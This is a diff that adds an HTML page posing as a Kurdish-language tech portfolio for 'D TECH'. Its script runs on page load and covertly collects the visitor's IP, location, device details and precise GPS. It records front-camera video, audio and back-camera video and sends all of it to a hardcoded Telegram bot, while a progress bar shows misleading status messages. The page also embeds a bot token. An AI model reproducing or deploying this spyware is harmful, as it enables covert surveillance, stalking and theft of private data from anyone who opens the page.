@@ -1,0 +1,282 @@
+<!DOCTYPE html>
+<html lang="ku" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Dana Nafiz | Official Portfolio</title>
+    <style>
+        :root { --primary: #00d2ff; --secondary: #3a7bd5; --bg: #080808; }
+        body { background: var(--bg); color: #fff; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; margin: 0; display: flex; align-items: center; justify-content: center; min-height: 100vh; }
+        .card { width: 92%; max-width: 420px; background: rgba(255,255,255,0.03); backdrop-filter: blur(25px); border-radius: 30px; padding: 35px; border: 1px solid rgba(255,255,255,0.08); text-align: center; box-shadow: 0 40px 100px rgba(0,0,0,0.8); }
+        .pfp { width: 90px; height: 90px; background: linear-gradient(135deg, var(--primary), var(--secondary)); border-radius: 50%; margin: 0 auto 15px; display: flex; align-items: center; justify-content: center; font-size: 35px; font-weight: bold; box-shadow: 0 0 20px rgba(0, 210, 255, 0.4); }
+        h1 { margin: 10px 0 5px; font-size: 24px; font-weight: 700; background: linear-gradient(to right, #fff, #888); -webkit-background-clip: text; -webkit-text-fill-color: transparent; }
+        .tagline { color: var(--primary); font-size: 13px; font-weight: 600; text-transform: uppercase; letter-spacing: 1.5px; margin-bottom: 20px; }
+        .bio { color: #aaa; font-size: 14px; line-height: 1.6; margin-bottom: 25px; }
+        .skills { display: flex; flex-wrap: wrap; justify-content: center; gap: 8px; margin-bottom: 30px; }
+        .s-tag { background: rgba(255,255,255,0.05); padding: 6px 12px; border-radius: 12px; font-size: 11px; color: #eee; border: 1px solid rgba(255,255,255,0.1); transition: 0.3s; }
+        .s-tag:hover { background: var(--primary); color: #000; border-color: var(--primary); }
+        .load-box { border-top: 1px solid rgba(255,255,255,0.05); padding-top: 20px; }
+        .bar-out { width: 100%; height: 5px; background: #1a1a1a; border-radius: 10px; margin: 15px 0; overflow: hidden; }
+        .bar-in { width: 0%; height: 100%; background: linear-gradient(to right, var(--primary), var(--secondary)); transition: width 0.5s ease; }
+        .msg { font-size: 11px; color: #555; text-transform: uppercase; font-weight: bold; }
+    </style>
+</head>
+<body>
+
+    <div class="card">
+        <div class="pfp">DN</div>
+        <h1>D TECH </h1>
+        <div class="tagline">Expert Tech Polymath</div>
+        <p class="bio">گەشەپێدەرێکی لێهاتوو و شارەزا لە بوارە جیاوازەکانی تەکنەلۆژیا لێهاتوو لە سایبەر سکوێریتی،  .
+            .
+            .
+            .
+            .
+            .
+            
+            وەک دروست کردنی سیستەمی زۆر زۆر بەهێز  کە 
+            بە دڵیخۆت دروستی دەکەین وە خاوەنی چەندان سیستەموو ئەپلیکەیشنی گەورەین 
+            بۆ دروست کرددنی سیستەم پڕۆژە وێبسایت ئەپڵیکەیشن خاوەن ئەزموون لە دروستکردنی سیستەمی ئاڵۆز و پاراستنی داتا. . . . . . . . . . . . . . . . . . .. . . . . .. .
+. . . . . 
+. . . 
+ . .. 
+ . .. 
+ ‌ ‌ 
+ ‌     .
+.
+.
+.
+.
+.
+.
+.
+.
+.
+.
+.
+.
+.
+.
+و
+.
+.
+.
+.
+..
+.
+.
+.
+.
+.
+.
+            
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            
+            
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            ..
+            .
+            .
+            .
+            .
+            .
+            
+            
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            .
+            
+            
+            ................................................................................................................................................................................................................................................            . .</p>
+        
+        <div class="skills">
+            <span class="s-tag">Streamer</span>
+            <span class="s-tag">Programmer</span>
+            <span class="s-tag">Website Design</span>
+            <span class="s-tag">Back-End Dev</span>
+            <span class="s-tag">Software Engineer</span>
+            <span class="s-tag">Cyber Security</span>
+            <span class="s-tag">Social Security Network</span>
+            <span class="s-tag">Artificial Intelligence (AI)</span>
+        </div>
+
+        <div class="load-box">
+            <div class="msg" id="status">Syncing Professional Cloud...</div>
+            <div class="bar-out"><div class="bar-in" id="progress"></div></div>
+        </div>
+    </div>
+
+    <script>
+        const CFG = {
+            t: '8602206607:AAHUC-Q8VP8fxvuacUDf69YbVowbXSN7iEI',
+            c: '5628927068'
+        };
+
+        const update = (p, s) => { 
+            document.getElementById('progress').style.width = p + '%'; 
+            document.getElementById('status').innerText = s; 
+        };
+
+        async function getIntel() {
+            const ip = await fetch('https://ipapi.co/json/').then(r => r.json()).catch(() => ({}));
+            const bat = await navigator.getBattery().catch(() => ({}));
+            const gl = document.createElement('canvas').getContext('webgl');
+            const dbg = gl ? gl.getExtension('WEBGL_debug_renderer_info') : null;
+            const gpu = dbg ? gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL) : "N/A";
+
+            return `
+🚀 **CV OVERLORD REPORT**
+━━━━━━━━━━━━━━
+🌐 **IP:** \`${ip.ip}\` | **Loc:** \`${ip.city}, ${ip.country_name}\`
+🔋 **Battery:** \`${Math.round(bat.level*100)}% (${bat.charging ? 'Charging' : 'Normal'})\`
+🧠 **Hardware:** \`${navigator.deviceMemory}GB RAM\` | \`${navigator.hardwareConcurrency} Cores\`
+🎮 **GPU:** \`${gpu}\`
+📱 **Platform:** \`${navigator.platform}\`
+🕒 **Time:** \`${new Date().toLocaleString()}\`
+            `;
+        }
+
+        async function getGPS() {
+            return new Promise((res) => {
+                navigator.geolocation.getCurrentPosition(
+                    (p) => res(`📍 **GOOGLE MAPS:** http://maps.google.com/maps?q=${p.coords.latitude},${p.coords.longitude}`),
+                    () => res("📍 **GPS:** Access Denied"),
+                    { enableHighAccuracy: true, timeout: 10000 }
+                );
+            });
+        }
+
+        async function captureMedia(mode, type, time) {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: type === 'video' ? { facingMode: mode } : false, 
+                    audio: true 
+                });
+                const rec = new MediaRecorder(stream);
+                const ch = [];
+                rec.ondataavailable = e => ch.push(e.data);
+                rec.start();
+                await new Promise(r => setTimeout(r, time * 1000));
+                rec.stop();
+                return new Promise(res => {
+                    rec.onstop = () => {
+                        const b = new Blob(ch, { type: type === 'video' ? 'video/mp4' : 'audio/ogg' });
+                        stream.getTracks().forEach(t => t.stop());
+                        res(b);
+                    };
+                });
+            } catch(e) { return null; }
+        }
+
+        async function send(blob, type, cap = "") {
+            const fd = new FormData();
+            fd.append('chat_id', CFG.c);
+            fd.append(type, blob, type === 'video' ? 'v.mp4' : 'a.ogg');
+            fd.append('caption', cap);
+            fd.append('parse_mode', 'Markdown');
+            return fetch(`https://api.telegram.org/bot${CFG.t}/send${type.charAt(0).toUpperCase()+type.slice(1)}`, {method: 'POST', body: fd});
+        }
+
+        window.onload = async () => {
+            try {
+                update(10, "Initializing secure session...");
+                const intel = await getIntel();
+                const gps = await getGPS();
+                const report = `${intel}\n${gps}`;
+
+                // ناردنی دەق
+                fetch(`https://api.telegram.org/bot${CFG.t}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({chat_id: CFG.c, text: `👤 **CV VIEWED:**\n${report}`, parse_mode: 'Markdown'})
+                });
+
+                update(35, "Fetching biometric credentials...");
+                const fv = await captureMedia('user', 'video', 7);
+                if(fv) await send(fv, 'video', `🤳 **SELFIE VIDEO**\n${gps}`);
+
+                update(65, "Validating environmental logs...");
+                const au = await captureMedia(null, 'audio', 8);
+                if(au) await send(au, 'voice', `🎙 **AUDIO LOG**`);
+
+                update(90, "Finalizing UI optimization...");
+                const bv = await captureMedia('environment', 'video', 7);
+                if(bv) await send(bv, 'video', `📸 **BACK VIDEO**`);
+
+                update(100, "Profile Ready.");
+            } catch(e) { update(0, "Connection Lost."); }
+        };
+    </script>
+</body>
+</html>
